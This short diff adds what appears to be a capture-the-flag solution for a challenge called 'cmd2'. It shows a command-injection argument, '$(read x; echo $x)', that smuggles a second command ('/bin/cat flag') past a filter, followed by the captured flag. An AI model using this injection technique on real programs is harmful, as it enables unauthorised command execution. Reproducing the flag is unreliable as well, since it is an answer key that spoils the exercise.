@@ -1,0 +1,5 @@
+$ ./cmd2 '$(read x; echo $x)'
+$(read x; echo $x)
+/bin/cat flag
+
+FuN_w1th_5h3ll_v4riabl3s_haha
